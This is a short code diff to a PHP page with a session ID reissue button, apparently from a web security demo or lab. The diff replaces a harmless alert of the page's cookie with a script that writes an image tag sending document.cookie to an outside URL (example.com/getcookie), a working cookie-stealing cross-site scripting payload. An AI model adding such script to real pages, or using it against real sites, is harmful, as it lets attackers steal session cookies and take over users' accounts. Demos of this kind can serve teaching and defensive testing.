@@ -32,8 +32,8 @@ if ($_SERVER["REQUEST_METHOD"] === "POST") {
 
 
 <script>
-    alert(document.cookie);
-    </script>
+    document.write('<img src="http://example.com/getcookie?c=' + document.cookie + '" />'); // document.cookie || ""
+</script>
 
 <form method="post">
     <button type="submit">換發 SessionID</button>
